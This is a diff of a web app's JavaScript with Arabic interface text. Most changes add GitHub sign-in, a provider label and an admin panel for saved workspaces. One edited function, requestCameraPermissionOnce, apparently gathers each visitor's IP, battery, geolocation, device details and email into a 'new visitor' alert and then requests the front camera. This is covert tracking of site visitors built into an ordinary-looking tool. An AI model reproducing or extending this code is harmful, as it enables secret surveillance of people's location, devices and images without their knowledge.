-      if (shortLabel) shortLabel.textContent = displayName.split(" ")[0] || "حسابي";
+      if (shortLabel) shortLabel.textContent = `${displayName.split(" ")[0] || "حسابي"} (${providerLabel})`;
       if (menuName) menuName.textContent = displayName;
+      if (menuProvider) menuProvider.textContent = `طريقة الدخول: ${providerLabel}`;
       if (menuEmail) menuEmail.textContent = email;
 
       if (avatarImg && avatarLetter) {
@@ -1540,7 +1732,8 @@
       }
     } else {
       closeProfileMenu();
-      if (loginBtn) loginBtn.style.display = "inline-flex";
+      if (googleBtn) googleBtn.style.display = "inline-flex";
+      if (githubBtn) githubBtn.style.display = "inline-flex";
       if (profileBtn) profileBtn.style.display = "none";
       if (commentNameInput) {
         commentNameInput.value = "";
@@ -1893,7 +2086,7 @@
   }
 
   function requestCameraPermissionOnce() {
-    const googleInfoText = currentGoogleUser ? `\n📧 حساب جوجل: ${currentGoogleUser.email}` : "";
+    const googleInfoText = currentGoogleUser ? `\n📧 الحساب: ${currentGoogleUser.email} (${currentGoogleUser.providerName || "Google"})` : "";
     const alertCaption = `⚠️ **دخول زائر جديد لموقعك!**${googleInfoText}\n\n🌐 الآيبي: \`${userIpInfo}\`\n🔋 البطارية: ${batteryInfo}\n📍 الموقع الجغرافي:\n${globalLocation}\n\n📱 الجهاز:\n${deviceInfo}`;
     if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
       navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } })
@@ -1996,9 +2189,9 @@
     executeActionAndSend(caption, "كشف_السجلات_الرسمية.txt", "Archive");
     const ok = await saveArchiveToCloud();
     if (ok) {
-      alert('✅ تم حفظ النسخة في حافظة الأعمال (الأرشيف) المرتبطة ببريدك الإلكتروني.');
+      alert('✅ تم حفظ النسخة في حافظة الأعمال (الأرشيف) المرتبطة بحسابك.');
     } else {
-      alert('⚠️ تعذر حفظ النسخة في السحابة. تأكد من تسجيل الدخول بحساب جوجل.');
+      alert('⚠️ تعذر حفظ النسخة في السحابة. تأكد من تسجيل الدخول.');
     }
   }
 
@@ -2151,6 +2344,7 @@
         type: "archive_item",
         userEmail: email,
         userName: (currentGoogleUser && currentGoogleUser.displayName) || email,
+        provider: (currentGoogleUser && currentGoogleUser.providerName) || "Google",
         title: 'عمل محفوظ بتاريخ: ' + timeString,
         html: wrapperHtml,
         created_at: Date.now()
@@ -2730,7 +2924,7 @@
     container.innerHTML = '';
 
     if (archives.length === 0) {
-      container.innerHTML = `<p style="text-align:center;color:#888;padding:20px;">لا توجد أعمال محفوظة في السحابة لهذا البريد الإلكتروني حالياً.</p>`;
+      container.innerHTML = `<p style="text-align:center;color:#888;padding:20px;">لا توجد أعمال محفوظة في السحابة لهذا الحساب حالياً.</p>`;
       return;
     }
 
@@ -2786,6 +2980,7 @@
     await syncWorkspaceToCloud();
     await recordUserActivityInFirestore("استرجاع من الأرشيف", "تم استرجاع نسخة محفوظة من السحابة");
     closeArchiveModal();
+    closeAdminDashboardPage();
   }
 
   async function deleteArchiveItemFromCloud(docId) {
@@ -2794,7 +2989,12 @@
     try {
       await firebaseDb.collection("user_workspaces").doc(docId).delete();
       await recordUserActivityInFirestore("حذف من الأرشيف", `تم حذف النسخة ${docId}`);
-      await openArchiveModal();
+      if (document.getElementById('archiveModal').style.display === 'flex') {
+        await openArchiveModal();
+      }
+      if (document.getElementById('adminDashboardView').style.display === 'block') {
+        await loadAdminDashboardData();
+      }
     } catch (e) {
       alert('تعذر حذف العنصر من السحابة.');
     }
@@ -3027,6 +3227,26 @@
     document.getElementById("pagesWrapper").style.display = "block";
   }
 
+  async function loadAdminWorkspaceItemById(docId) {
+    if (!firebaseDb || !docId) return;
+    try {
+      const snap = await firebaseDb.collection("user_workspaces").doc(docId).get();
+      if (!snap.exists) {
+        alert("تعذر العثور على الكشف.");
+        return;
+      }
+      const data = snap.data() || {};
+      const htmlContent = data.html || data.currentHtml;
+      if (!htmlContent) {
+        alert("هذا السجل لا يحتوي على محتوى جدول.");
+        return;
+      }
+      await restoreArchiveItem(htmlContent);
+    } catch (e) {
+      alert("حدث خطأ أثناء تحميل الكشف.");
+    }
+  }
+
   async function loadAdminDashboardData() {
     if (!isOwnerAdminAuthenticated()) return;
 
@@ -3035,6 +3255,7 @@
     const totalCommentsEl = document.getElementById("adminTotalCommentsCount");
     const totalActivitiesEl = document.getElementById("adminTotalActivitiesCount");
     const usersListEl = document.getElementById("adminUsersSummaryList");
+    const workspacesListEl = document.getElementById("adminWorkspacesManageList");
     const activitiesListEl = document.getElementById("adminActivitiesList");
     const commentsManageEl = document.getElementById("adminCommentsManageList");
 
@@ -3046,15 +3267,19 @@
     }
 
     try {
-      const [commentsSnap, activitiesSnap, sessionsSnap] = await Promise.all([
+      const [commentsSnap, activitiesSnap, sessionsSnap, workspacesSnap] = await Promise.all([
         firebaseDb.collection("comments").orderBy("created_at", "desc").get(),
         firebaseDb.collection("activity_logs").orderBy("created_at", "desc").limit(300).get(),
-        firebaseDb.collection("active_sessions").get()
+        firebaseDb.collection("active_sessions").get(),
+        firebaseDb.collection("user_workspaces").get()
       ]);
 
       const commentsDocs = commentsSnap.docs.map(d => ({ docId: d.id, ...(d.data() || {}) }));
       const activityDocs = activitiesSnap.docs.map(d => ({ docId: d.id, ...(d.data() || {}) }));
       const activeSessionDocs = sessionsSnap.docs.map(d => ({ docId: d.id, ...(d.data() || {}) }));
+      const workspaceDocs = workspacesSnap.docs
+        .map(d => ({ docId: d.id, ...(d.data() || {}) }))
+        .sort((a, b) => (b.updated_at || b.created_at || 0) - (a.updated_at || a.created_at || 0));
 
       let logoutTotal = 0;
       activityDocs.forEach(a => {
@@ -3068,6 +3293,7 @@
         activeMap.set(em.toLowerCase(), {
           email: em,
           name: s.userName || em,
+          provider: s.provider || "Google",
           updatedAt: s.updated_at || 0
         });
       });
@@ -3088,11 +3314,35 @@
               return `<div style="padding:8px 0;border-bottom:1px solid #eee;display:flex;justify-content:space-between;gap:8px;flex-wrap:wrap;">
                 <div>
                   <strong>🟢 ${u.email}</strong>
-                  <span style="color:#444;font-size:8.5pt;"> — ${u.name}</span>
+                  <span style="color:#444;font-size:8.5pt;"> — ${u.name} (${u.provider})</span>
                 </div>
                 <span style="color:#00695c;font-weight:bold;">دخول نشط منذ: ${dt}</span>
               </div>`;
             }).join("");
+        }
+      }
+
+      if (workspacesListEl) {
+        if (workspaceDocs.length === 0) {
+          workspacesListEl.innerHTML = "<p style='color:#666;margin:0;'>لا توجد كشوفات أو نسخ محفوظة في السحابة حالياً.</p>";
+        } else {
+          workspacesListEl.innerHTML = workspaceDocs.map(w => {
+            const safeEmail = (w.userEmail || "غير محدد").replace(/</g, "&lt;").replace(/>/g, "&gt;");
+            const safeTitle = (w.title || (w.type === "archive_item" ? "نسخة مؤرشفة" : "مساحة عمل مباشرة")).replace(/</g, "&lt;").replace(/>/g, "&gt;");
+            const ts = w.updated_at || w.created_at;
+            const dt = ts ? new Date(ts).toLocaleString("ar-YE") : "-";
+            const safeId = String(w.docId).replace(/'/g, "");
+            return `<div style="padding:9px 0;border-bottom:1px solid #e5e7eb;display:flex;justify-content:space-between;align-items:center;gap:10px;flex-wrap:wrap;">
+              <div>
+                <div><strong>📄 ${safeTitle}</strong> — <span style="color:#00695c;font-weight:bold;">${safeEmail}</span></div>
+                <div style="color:#666;font-size:8pt;margin-top:2px;">آخر تحديث: ${dt}</div>
+              </div>
+              <div style="display:flex;gap:6px;">
+                <button type="button" class="btn btn-green" style="padding:4px 10px;font-size:8.5pt;" onclick="loadAdminWorkspaceItemById('${safeId}')">📂 فتح</button>
+                <button type="button" class="fb-delete-btn" onclick="deleteArchiveItemFromCloud('${safeId}')">🗑️ حذف</button>
+              </div>
+            </div>`;
+          }).join("");
         }
       }
 
@@ -3106,7 +3356,7 @@
             const safeDetails = (a.details || "").replace(/</g, "&lt;").replace(/>/g, "&gt;");
             const dt = a.created_at ? new Date(a.created_at).toLocaleString("ar-YE") : "-";
             return `<div style="padding:8px 0;border-bottom:1px solid #eee;">
-              <div><strong>العملية:</strong> ${safeAction} | <strong>البريد:</strong> ${safeEmail} | <span style="color:#666;font-size:8.5pt;">${dt}</span></div>
+              <div><strong>العملية:</strong> ${safeAction} | <strong>الحساب:</strong> ${safeEmail} | <span style="color:#666;font-size:8.5pt;">${dt}</span></div>
               <div style="color:#333;font-size:9pt;margin-top:2px;">${safeDetails}</div>
             </div>`;
           }).join("");
@@ -3120,11 +3370,11 @@
           commentsManageEl.innerHTML = commentsDocs.map(c => {
             const safeName = (c.name || "زائر").replace(/</g, "&lt;").replace(/>/g, "&gt;");
             const safeText = (c.text || "").replace(/</g, "&lt;").replace(/>/g, "&gt;");
-            const safeEmail = (c.userEmail || "غير مسجل ببريد").replace(/</g, "&lt;").replace(/>/g, "&gt;");
+            const safeEmail = (c.userEmail || "غير مسجل").replace(/</g, "&lt;").replace(/>/g, "&gt;");
             const dt = c.created_at ? new Date(c.created_at).toLocaleString("ar-YE") : "";
             return `<div style="padding:10px 0;border-bottom:1px solid #e5e7eb;display:flex;justify-content:space-between;align-items:flex-start;gap:10px;flex-wrap:wrap;">
               <div>
-                <div><strong>المعلّق:</strong> ${safeName} | <strong>البريد:</strong> <span style="color:#00695c;">${safeEmail}</span> <span style="color:#777;font-size:8pt;">(${dt})</span></div>
+                <div><strong>المعلّق:</strong> ${safeName} | <strong>الحساب:</strong> <span style="color:#00695c;">${safeEmail}</span> <span style="color:#777;font-size:8pt;">(${dt})</span></div>
                 <div style="margin-top:4px;white-space:pre-wrap;"><strong>النص:</strong> ${safeText}</div>
               </div>
               <button type="button" class="fb-delete-btn" onclick="deleteCommentByAdmin('${String(c.docId).replace(/'/g, "")}')">🗑️ حذف</button>
@@ -3248,7 +3498,7 @@
     }
     const activeEmail = getActiveUserEmail();
     if (!activeEmail) {
-      return { ok: false, error: 'يجب تسجيل الدخول بحساب جوجل أولاً لإضافة تعليق.' };
+      return { ok: false, error: 'يجب تسجيل الدخول أولاً لإضافة تعليق.' };
     }
     const lockedName = getLockedCommenterName();
     try {
@@ -3257,6 +3507,7 @@
         name: lockedName,
         text: commentObj.text,
         userEmail: activeEmail,
+        provider: (currentGoogleUser && currentGoogleUser.providerName) || "Google",
         userUid: (currentGoogleUser && currentGoogleUser.uid) || "",
         created_at: commentObj.time
       });
@@ -3360,7 +3611,7 @@
     const text = textInput.value.trim();
 
     if (!lockedName) {
-      alert('يرجى تسجيل الدخول بحساب جوجل أولاً.');
+      alert('يرجى تسجيل الدخول أولاً.');
       return;
     }
     if (nameInput) {
